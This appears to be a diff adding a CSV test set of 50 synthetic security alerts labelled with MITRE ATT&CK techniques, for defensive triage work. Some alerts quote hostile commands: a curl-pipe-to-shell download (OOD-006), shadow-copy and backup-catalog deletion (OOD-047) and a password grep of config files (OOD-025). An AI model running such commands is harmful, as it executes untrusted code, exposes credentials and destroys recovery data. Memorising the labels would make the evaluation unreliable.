@@ -1,0 +1,51 @@
+alert_id,alert_text,technique_id,tactic_ids,scenario
+OOD-001,"2026-10-03T08:14:22Z CORP-WS-0142 accepted an interactive SMB session from 185.73.44.19 using svc_backup; a domain controller audit showed the account had been re-enabled by an administrator immediately before authentication during an unapproved recovery attempt.",T1078,"['TA0001', 'TA0003', 'TA0004', 'TA0005']",Authentication anomaly
+OOD-002,2026-10-03T09:27:10Z VPN-GW-01 accepted a remote login for j.martin from 203.0.113.77; the account had no prior VPN activity in the last 30 days.,T1133,"['TA0001', 'TA0003']",External remote access
+OOD-003,2026-10-03T10:02:41Z MAIL-SEC-02 quarantined an inbound invoice_7841.xlsm attachment delivered to finance@northwind.example from a newly registered sender domain.,T1566.001,['TA0001'],Phishing attachment
+OOD-004,"2026-10-03T10:18:55Z On HOST-ACCT-22, WINWORD.EXE spawned powershell.exe with -NoProfile -EncodedCommand and a hidden window.",T1059.001,['TA0002'],Suspicious PowerShell
+OOD-005,2026-10-03T11:05:03Z APP-SRV-07 recorded cmd.exe /c whoami && net localgroup administrators launched by an IIS worker process.,T1059.003,['TA0002'],Suspicious command shell
+OOD-006,2026-10-03T11:46:19Z LNX-BUILD-03 auditd reported /bin/sh -c curl -fsSL http://198.51.100.24/a.sh | sh under the www-data account.,T1059.004,['TA0002'],Unix shell execution
+OOD-007,2026-10-03T12:11:38Z DEV-LNX-11 started python3 /tmp/.cache/update.py from a shell spawned by an SSH session.,T1059.006,['TA0002'],Python execution
+OOD-008,2026-10-03T12:43:06Z WIN-ENG-031 regsvr32.exe loaded C:\Users\Public\mscore.dll with the /s switch immediately after an unsigned download.,T1218.010,['TA0005'],Regsvr32 proxy execution
+OOD-009,2026-10-03T13:09:27Z EDR observed powershell.exe on HOST-HR-05 downloading update.bin from 198.51.100.42:443 into C:\ProgramData\.,T1105,['TA0011'],Payload transfer
+OOD-010,2026-10-03T13:36:50Z PROXY-04 recorded beacon-like HTTPS POST requests from 10.20.8.14 to 198.51.100.88/api/v2 with a 60-second interval.,T1071.001,['TA0011'],Web C2 connection
+OOD-011,2026-10-03T14:02:14Z DNS-RESOLVER-01 detected 47 TXT queries for randomly generated subdomains of cdn-sync.example from endpoint 10.20.4.91 in five minutes.,T1071.004,['TA0011'],DNS C2 pattern
+OOD-012,2026-10-03T14:28:33Z NETFLOW-CORE-02 flagged an SSH session from 10.20.2.18 carrying sustained traffic to 198.51.100.19:8443 through a non-standard tunnel.,T1572,['TA0011'],Protocol tunnel
+OOD-013,2026-10-03T15:01:47Z DC-02 recorded a successful RDP logon to FILE-17 from 10.20.6.44 using the domain account a.dupont outside the user's workstation.,T1021.001,['TA0008'],RDP lateral movement
+OOD-014,2026-10-03T15:19:05Z FILE-17 logged ADMIN$ access from 10.20.6.44 followed by a binary copy to C:\Windows\Temp\svc.exe.,T1021.002,['TA0008'],SMB admin share movement
+OOD-015,2026-10-03T15:42:26Z WINRM-05 reported a remote PowerShell session from 10.20.9.23 to DB-03 under a newly created administrator account.,T1021.006,['TA0008'],WinRM lateral movement
+OOD-016,"2026-10-03T16:04:12Z NDR-01 detected HOST-DEV-04 probing TCP ports 22, 80, 135, 139, 445 and 3389 across 10.20.30.0/24.",T1046,['TA0007'],Network service scan
+OOD-017,2026-10-03T16:27:40Z EDR on WIN-SALES-18 captured net user and net localgroup administrators executed by powershell.exe.,T1087.001,['TA0007'],Local account discovery
+OOD-018,2026-10-03T16:51:08Z EDR on VDI-204 observed tasklist /v followed by a filter for lsass.exe and winlogon.exe.,T1057,['TA0007'],Process discovery
+OOD-019,"2026-10-03T17:13:59Z HOST-OPS-09 executed systeminfo and wmic computersystem get model,manufacturer from a temporary batch file.",T1082,['TA0007'],System information discovery
+OOD-020,"2026-10-03T17:32:18Z EDR on LNX-DB-02 recorded ip addr, route and cat /etc/resolv.conf issued within the same shell session.",T1016,['TA0007'],Network configuration discovery
+OOD-021,2026-10-03T17:56:43Z WIN-APP-12 ran netstat -ano and immediately queried the owning process for connections to 10.20.0.10:1433.,T1049,['TA0007'],Network connection discovery
+OOD-022,2026-10-04T07:44:21Z EDR blocked a handle-open request from C:\Temp\dbg.exe to lsass.exe with PROCESS_VM_READ access on WIN-FIN-08.,T1003.001,['TA0006'],LSASS access
+OOD-023,2026-10-04T08:06:37Z DC-01 generated a new shadow copy and accessed ntds.dit from a process running as backup_operator.,T1003.003,['TA0006'],NTDS extraction
+OOD-024,2026-10-04T08:33:52Z EDR detected an unsigned utility reading Chrome Login Data and Local State under C:\Users\r.lee\AppData\Local\Google\Chrome\User Data.,T1555.003,['TA0006'],Browser credential access
+OOD-025,2026-10-04T09:02:10Z DLP sensor flagged grep -R password /opt/apps/config on LNX-APP-06 followed by a copy to /tmp/.out.,T1552.001,['TA0006'],Credentials in files
+OOD-026,"2026-10-04T09:28:46Z AUTH-01 recorded 184 failed logons for account svc_reports from 10.20.44.18, followed by one successful authentication.",T1110.001,['TA0006'],Password guessing
+OOD-027,2026-10-04T09:51:03Z WIN-MKT-12 created HKCU\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveUpdate pointing to C:\Users\Public\odupdate.exe.,T1547.001,"['TA0003', 'TA0004']",Registry Run Key persistence
+OOD-028,2026-10-04T10:17:29Z HOST-IT-27 created service WinUpdateAssist with ImagePath C:\ProgramData\wua.exe and StartType AUTO_START.,T1543.003,"['TA0003', 'TA0004']",Windows service persistence
+OOD-029,2026-10-04T10:43:15Z WIN-OPS-03 created scheduled task \Microsoft\Windows\Telemetry\CacheSync running C:\Users\Public\sync.exe at logon.,T1053.005,"['TA0002', 'TA0003', 'TA0004']",Scheduled task persistence
+OOD-030,2026-10-04T11:05:44Z EDR detected a new WMI __EventFilter and CommandLineEventConsumer on WIN-RD-02 launching powershell.exe when a user logs on.,T1546.003,"['TA0003', 'TA0004']",WMI event persistence
+OOD-031,2026-10-04T11:36:20Z EDR observed signed viewer.exe loading the unsigned C:\Users\Public\version.dll from its application directory.,T1574.002,"['TA0003', 'TA0004', 'TA0005']",DLL side-loading
+OOD-032,2026-10-04T12:02:57Z WIN-ADMIN-06 spawned an elevated cmd.exe through fodhelper.exe without a corresponding consent.exe prompt.,T1548.002,"['TA0004', 'TA0005']",UAC bypass
+OOD-033,2026-10-04T12:26:11Z EDR recorded an IIS worker process duplicating a SYSTEM token and creating a child process under the SYSTEM security context.,T1134.001,"['TA0004', 'TA0005']",Token impersonation
+OOD-034,"2026-10-04T12:48:38Z Malware sandbox telemetry showed sample.bin querying physical memory size, CPU count and the presence of a hypervisor before exiting.",T1497.001,"['TA0005', 'TA0007']",Sandbox evasion
+OOD-035,2026-10-04T13:14:09Z WIN-ENDPOINT-19 changed the Microsoft Defender real-time monitoring registry policy and stopped the WinDefend service.,T1562.001,['TA0005'],Security tool modification
+OOD-036,2026-10-04T13:39:26Z EDR reported a PowerShell script containing a high-entropy Base64 blob and multiple string concatenations executed from C:\ProgramData\.,T1027,['TA0005'],Obfuscated payload
+OOD-037,2026-10-04T14:01:45Z WIN-DC-03 executed del /f /q C:\Windows\Temp\stage_4421.zip from cmd.exe immediately after archive creation; no shadow-copy operation was observed.,T1070.004,['TA0005'],File deletion
+OOD-038,2026-10-04T14:27:18Z LNX-WEB-04 created hidden file /var/tmp/.cache/.kworker and set permissions to 700 immediately after a web-shell alert.,T1564.001,['TA0005'],Hidden file activity
+OOD-039,2026-10-04T14:52:31Z WIN-APP-03 modified HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell outside the approved change window.,T1112,['TA0005'],Registry modification
+OOD-040,"2026-10-04T15:16:54Z FILE-09 created C:\Users\Public\finance_2026.7z containing 1,842 documents before an outbound connection.",T1560.001,['TA0009'],Archive staging
+OOD-041,2026-10-04T15:42:07Z EDR observed powershell.exe copying browser history and project files into C:\ProgramData\cache\stage before compression.,T1074.001,['TA0009'],Local data staging
+OOD-042,"2026-10-04T16:08:22Z CLOUD-AUDIT-01 recorded an unusual bulk export of 6,420 mailbox messages from shared mailbox finance@northwind.example.",T1114.002,['TA0009'],Remote email collection
+OOD-043,2026-10-04T16:33:46Z FILE-12 generated a scripted inventory of PDFs and spreadsheets across \FS01\Finance and saved the results to a local staging folder.,T1119,['TA0009'],Automated collection
+OOD-044,2026-10-04T17:01:13Z NETFLOW-EDGE-01 detected 312 MB uploaded from 10.20.12.55 to the established HTTPS beacon at 198.51.100.88.,T1041,['TA0010'],Exfiltration over C2
+OOD-045,2026-10-04T17:24:39Z CASB-02 detected a new OAuth application uploading C:\Users\Public\finance_2026.7z to an unsanctioned cloud storage tenant.,T1567.002,['TA0010'],Cloud storage exfiltration
+OOD-046,2026-10-04T17:49:05Z EDR detected rapid AES encryption of user documents with a new .locked extension on 37 workstations in the same subnet.,T1486,['TA0040'],Data encryption impact
+OOD-047,2026-10-04T18:12:28Z WIN-DC-03 executed wbadmin delete catalog and vssadmin delete shadows /all /quiet from a service account session.,T1490,['TA0040'],Recovery inhibition
+OOD-048,2026-10-04T18:37:16Z EDR flagged an unsigned process registering a low-level keyboard hook and writing keystroke data to C:\ProgramData\kbd.bin.,T1056.001,"['TA0006', 'TA0009']",Keylogging
+OOD-049,2026-10-04T19:03:41Z EDR detected access to Edge Cookies and Web Data by a process launched from C:\Users\Public\browserdiag.exe.,T1539,['TA0006'],Web session cookie theft
+OOD-050,2026-10-04T19:26:57Z FILE-21 logged an outbound SMB authentication attempt to 198.51.100.61 after a remote user opened a crafted shortcut file.,T1187,['TA0006'],Forced authentication
